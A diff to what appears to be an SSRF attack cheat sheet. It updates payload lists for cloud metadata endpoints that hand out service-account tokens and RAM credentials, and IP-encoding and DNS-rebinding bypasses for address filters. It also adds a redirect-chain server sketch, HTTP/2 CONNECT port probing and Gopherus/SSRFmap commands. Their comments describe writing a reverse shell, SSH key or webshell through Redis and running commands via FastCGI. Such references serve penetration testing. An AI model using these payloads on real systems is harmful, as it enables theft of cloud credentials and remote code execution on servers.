@@ -59,8 +59,7 @@ http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/def
 http://metadata.google.internal/computeMetadata/v1/project/project-id
 http://metadata.google.internal/computeMetadata/v1/instance/attributes/
   Header: Metadata-Flavor: Google
-# legacy v1beta1 endpoint sometimes skips the header requirement:
-http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token?alt=json
+# v1beta1 / v0.1 (no header needed) were shut down by Google on 2020-09-30; do not rely on them.
 # IP form if DNS is filtered:
 http://169.254.169.254/computeMetadata/v1/… (still needs Metadata-Flavor)
 ```
@@ -83,7 +82,10 @@ http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&res
 ```text
 http://169.254.169.254/metadata/v1/                         # DigitalOcean
 http://169.254.169.254/metadata/v1.json
-http://100.100.100.100/latest/meta-data/                    # Alibaba Cloud
+http://100.100.100.200/latest/meta-data/                    # Alibaba Cloud ECS (Alibaba docs)
+http://100.100.100.200/latest/meta-data/ram/security-credentials/   # RAM role name, then /<role>
+# Alibaba security hardening mode: PUT /latest/api/token with X-aliyun-ecs-metadata-token-ttl-seconds: 1..21600,
+# then GET with X-aliyun-ecs-metadata-token: <token> (same shape as AWS IMDSv2)
 http://169.254.169.254/opc/v2/instance/                     # Oracle OCI (Header: Authorization: Bearer Oracle)
 http://169.254.169.254/openstack/latest/meta_data.json      # OpenStack
 http://169.254.169.254/metadata/v1/maintenance              # various
@@ -106,8 +108,9 @@ http://127.0.0.1.nip.io/ http://localtest.me/   http://[::1]/        http://[::f
 http://2852039166/       (decimal)              http://0xA9FEA9FE/   (hex)
 http://0251.0376.0251.0376/   (octal)           http://[::ffff:169.254.169.254]/
 http://[::ffff:a9fe:a9fe]/    (IPv4-mapped IPv6 hex)
-http://169.254.169.254.nip.io/                  http://a9fe-a9fe.sslip.io/
-# mixed / enclosed-alphanumeric unicode digits defeat some naive parsers
+http://169.254.169.254.nip.io/                  http://169-254-169-254.sslip.io/
+# enclosed-alphanumeric / fullwidth characters: only work where the client applies IDNA/NFKC to the host
+# after the validator checked the raw string (Orange Tsai 2017, e.g. ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ)
 ```
 
 ## 8. URL-parser confusion (validator vs HTTP client disagree)
@@ -129,10 +132,9 @@ http://169.254.169.254：80/                           # fullwidth colon
 # public services with two A records that alternate:
 http://7f000001.c0a80001.rbndr.us/          # 127.0.0.1 <-> 192.168.0.1
 http://<pubip-hex>.<internal-hex>.rbndr.us/
-http://A.B.C.D.1time.169.254.169.254.<svc>/ # one-time rebind services
 # your own authoritative DNS with TTL=0 answering public first, then 169.254.169.254
-# Caching-defeat (Spray&Pray4Bind, Azure CVE-2025-29972): many concurrent lookups to win the
-# race against resolver caching — spray requests, pray one fetch lands after the flip.
+# Spray&Pray4Bind (Tokarev, CODE BLUE 2025, Azure CVE-2025-29972): a rebinding variant built to beat
+# resolver caching; many parallel attempts so one fetch resolves after the flip.
 # Confirm: same hostname validated OK, then the fetch resolves internally.
 ```
 
@@ -144,6 +146,22 @@ url=https://your-redirector.test/go     -> 302 Location: http://169.254.169.254/
 # downgrade scheme on redirect (survives naive http-only allowlists):
                                          -> 302 Location: gopher://127.0.0.1:6379/_...
 # chain multiple 30x if the client caps redirect depth loosely
+# Redirect-loop disclosure for blind SSRF (Shah, Searchlight Cyber 2025-06-23): a redirector that steps the
+# status code up each hop (301, 302 ... 305 ... 310) and finally 302s to the internal URL made one app print
+# every hop plus the final internal 200 body. Minimal Flask sketch (your own server):
+#   @app.route('/r/<int:n>')
+#   def r(n): return redirect(f'/r/{n+1}', code=min(301+n, 310)) if n < 10 else redirect(TARGET, code=302)
+# Note 304/306 are not redirects in most clients; watch which codes the target follows.
+```
+
+## 10b. HTTP/2 CONNECT through a reverse proxy (flomb 2025-09-15)
+
+```text
+# Needs a proxy that accepts CONNECT over HTTP/2 to arbitrary targets (Envoy allow_connect, Apache
+# ProxyRequests/AllowCONNECT with h2/h2c). One TLS connection (ALPN h2), one stream per probe:
+HEADERS  :method CONNECT   :authority 10.0.0.5:8080        (no END_STREAM)
+# :status 200 = port open ; :status 503 + DATA error + RST_STREAM = closed (RST_STREAM is the reliable tell)
+# Tool: http2ConnTun  https://github.com/fl0mb/HTTP2-CONNECT-Tunnel
 ```
 
 ## 11. Schemes beyond HTTP
@@ -161,12 +179,12 @@ gopher://127.0.0.1:6379/_<url-encoded RESP bytes>          # arbitrary TCP → R
 
 ```bash
 # Redis: write a cron reverse shell / SSH key / webshell to web root (safe-PoC: write a canary)
-python3 gopherus.py --exploit redis
+gopherus --exploit redis                      # Gopherus is Python 2 (#!/usr/bin/python2)
 # -> gopher://127.0.0.1:6379/_*1%0d%0a...  (paste into the SSRF url param)
 # FastCGI (php-fpm): execute PHP / run a command
-python3 gopherus.py --exploit fastcgi
+gopherus --exploit fastcgi
 # SMTP: send mail from the internal relay
-python3 gopherus.py --exploit smtp
+gopherus --exploit smtp
 # MySQL (no-auth / trusted localhost), Postgres, memcached, Zabbix — gopherus menu
 # Automated:
 python3 ssrfmap.py -r request.txt -p url -m readfiles,portscan,redis,fastcgi,networkscan,alibaba,aws,gce,axfr
